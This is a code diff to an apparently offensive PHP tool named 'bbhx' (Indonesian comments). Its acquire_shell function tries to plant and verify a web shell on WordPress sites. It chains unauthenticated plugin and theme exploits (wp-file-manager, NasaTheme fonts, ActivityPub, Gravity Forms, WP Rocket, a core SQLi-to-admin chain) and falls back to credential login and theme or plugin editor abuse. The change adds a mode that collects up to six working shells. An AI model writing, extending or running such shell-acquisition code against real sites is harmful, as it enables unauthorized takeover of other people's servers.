@@ -3,19 +3,37 @@
  * bbhx — acquire
  * orchestrator acquire_shell (urutan strategi unauth -> admin -> login)
  *
+ * Mode koleksi (opsional, dipakai `auto --auto-full`): panggil dengan argumen ke-4 array kosong
+ *   $cands = [];
+ *   $first = acquire_shell($h, $opts, $recon, $cands);
+ * Semua kandidat shell yang terverifikasi dikumpulin di $cands (maks 6), state TIDAK ditulis
+ * (pemanggil yang pilih terbaik via auto_pick_shell lalu save_state). Tanpa argumen ke-4,
+ * perilaku lama: berhenti di sukses pertama + save_state.
+ *
  * Pecahan dari bbhx.php (monolith). Di-require oleh bbhx.php.
  */
 
 // ------------------------------------------------------------------ acquire shell (orchestrator)
-function acquire_shell(Http $h, array $opts, array $recon = []) {
+function acquire_shell(Http $h, array $opts, array $recon = [], &$candidates = null) {
     $shellName = $opts['shell'] ?: 'bbhx.php';
     $uploadsUrl = $recon['uploads']['url'] ?? $h->u('/wp-content/uploads/');
+    $collect = is_array($candidates);
+    $cap = 6;
+    // catat kandidat; return true = berhenti (non-koleksi selalu true, koleksi cuma kalau kena batas)
+    $hit = function (array $shell) use (&$candidates, $collect, $h, $cap) {
+        if ($collect) {
+            $candidates[] = $shell;
+            return count($candidates) >= $cap;
+        }
+        save_state($h->base, ['shell' => $shell]);
+        return true;
+    };
 
     // 0) cache / shell lama masih hidup?
     $st = load_state($h->base);
     if (!empty($st['shell']['url']) && verify_shell($h, $st['shell']['url'])) {
         ok('shell cache masih hidup: ' . $st['shell']['url']);
-        return $st['shell'];
+        if ($hit($st['shell'])) return $st['shell'];
     }
 
     // 1) wp-file-manager (jalur unauth) — cek juga via file utama kalau readme.txt gak ada
@@ -25,10 +43,9 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
         $url = try_elfinder($h, $uploadsUrl, $shellName);
         if ($url && verify_shell($h, $url)) {
             $shell = shell_stamp(['url' => $url, 'type' => 'elfinder (wp-file-manager)', 'user' => null]);
-            save_state($h->base, ['shell' => $shell]);
-            return $shell;
+            if ($hit($shell)) return $shell;
         }
-        warn('jalur wp-file-manager gagal / connector terkunci');
+        if (!$collect || !$candidates) warn('jalur wp-file-manager gagal / connector terkunci');
     }
 
     // 1a) tema NasaTheme (Flozen < 1.5.1 / Zella < 2.6.3): wp_handle_upload + zip_packet_font -> unzip ke uploads/nasa-custom-fonts
@@ -45,8 +62,7 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
             $url = try_nasa_fonts($h, $slug, $shellName, false, $ver);
             if ($url && verify_shell($h, $url)) {
                 $shell = shell_stamp(['url' => $url, 'type' => $slug . ' font upload (' . $tv['cve'] . ')', 'user' => null]);
-                save_state($h->base, ['shell' => $shell]);
-                return $shell;
+                if ($hit($shell)) return $shell;
             }
             warn('jalur ' . $slug . ' gagal (butuh tema aktif + handler wp_handle_upload terbuka + single-site/zip diizinkan; versi < ' . $tv['fixed'] . ')');
         }
@@ -88,11 +104,12 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
          },
          'hint' => 'butuh Ninja Forms + File Uploads aktif (versi <= 3.3.26)'],
         ['slug' => 'activitypub', 'type' => 'activitypub (CVE-2026-131965 emoji cache upload)',
+         'heavy' => true, // spawn payload server + sleep ladder
          'fn' => function () use ($h, $opts, $recon, $uploadsUrl) {
              $v = $recon['plugins']['activitypub']['version'] ?? null;
              return try_activitypub($h, $opts, $uploadsUrl, $v !== null && version_compare($v, '9.4.3', '>'), $v);
          },
-         'hint' => 'butuh plugin aktif + post komentar open + payload server ke-reach target (versi <= 9.4.3; atau --ap-url)'],
+         'hint' => 'butuh plugin aktif + post komentar open + payload server ke-reach target (versi <= 9.4.4; atau --ap-url)'],
         ['slug' => 'gravityforms', 'type' => 'gravityforms (form upload -> polyglot tmp/bulan)',
          'fn' => function () use ($h, $shellName, $opts, $recon, $uploadsUrl) {
              $v = $recon['plugins']['gravityforms']['version'] ?? null;
@@ -100,6 +117,7 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
          },
          'hint' => 'butuh halaman form GF + field File Upload (multifile = async; polyglot image mendarat, .php cuma kalau mimes site support)'],
         ['slug' => 'wp-rocket', 'type' => 'wp-rocket (beacon font -> Host Fonts Locally)',
+         'heavy' => true, // spawn TLS payload server
          'fn' => function () use ($h, $shellName, $opts, $recon, $uploadsUrl) {
              $v = $recon['plugins']['wp-rocket']['version'] ?? null;
              return try_wprocket($h, $shellName, $opts, $uploadsUrl, $v !== null && version_compare($v, '3.24.1', '>'), $v);
@@ -115,15 +133,18 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
     foreach ($unauth as $m) {
         if (!isset($recon['plugins'][$m['slug']])) continue;
         if (!auto_slug_allowed($m['slug'], $opts)) { dbg('skip ' . $m['slug'] . ' (--only/--skip)'); continue; }
+        if ($collect && !empty($candidates) && !empty($m['heavy'])) {
+            dbg('skip ' . $m['slug'] . ' (mode koleksi: sudah ada ' . count($candidates) . ' kandidat, vektor payload-server dilewati)');
+            continue;
+        }
         $ver = !empty($recon['plugins'][$m['slug']]['version']) ? ' v' . $recon['plugins'][$m['slug']]['version'] : '';
         info($m['slug'] . $ver . ' terdeteksi -> coba ' . $m['type'] . ' (unauth)...');
         $url = $m['fn']();
         if ($url && verify_shell($h, $url)) {
             $shell = shell_stamp(['url' => $url, 'type' => $m['type'], 'user' => null]);
-            save_state($h->base, ['shell' => $shell]);
-            return $shell;
+            if ($hit($shell)) return $shell;
         }
-        warn('jalur ' . $m['slug'] . ' gagal (' . $m['hint'] . ')');
+        if (!$collect || !$candidates) warn('jalur ' . $m['slug'] . ' gagal (' . $m['hint'] . ')');
     }
 
     // 1b2) WP2Shell (CVE-2026-63030 + CVE-2026-60137): core unauth SQLi -> REST batch desync -> admin baru
@@ -189,24 +210,26 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
                 ['theme editor',      function () use ($h, $themes) { return try_theme_editor($h, $themes); }],
                 ['plugin editor',     function () use ($h) { return try_plugin_editor($h); }],
             ];
+            $comboHit = false;
             foreach ($attempts as $i => $a) {
                 list($label, $fn) = $a;
                 info("strategi: $label");
                 $url = $fn();
                 if ($url && verify_shell($h, $url)) {
+                    $comboHit = true;
                     $shell = shell_stamp(['url' => $url, 'type' => $label . $src, 'user' => $u]);
-                    save_state($h->base, ['shell' => $shell]);
-                    return $shell;
+                    if ($hit($shell)) return $shell;
                 }
                 dbg("$label: " . var_export($url, true) . ' (verif gagal)');
             }
-            warn("login $u OK tapi semua strategi upload/editor gagal");
+            if (!$comboHit) warn("login $u OK tapi semua strategi upload/editor gagal");
         }
     } else {
-        warn('tidak ada kredensial (-U/-P) dan jalur unauth juga gagal');
-        dim('contoh: php bbhx.php -u ' . $h->base . ' shell -U admin -P <password>');
+        if (!$collect || !$candidates) {
+            warn('tidak ada kredensial (-U/-P) dan jalur unauth juga gagal');
+            dim('contoh: php bbhx.php -u ' . $h->base . ' shell -U admin -P <password>');
+        }
     }
+    if ($collect && !empty($candidates)) return $candidates[0];
     return null;
 }
-
-
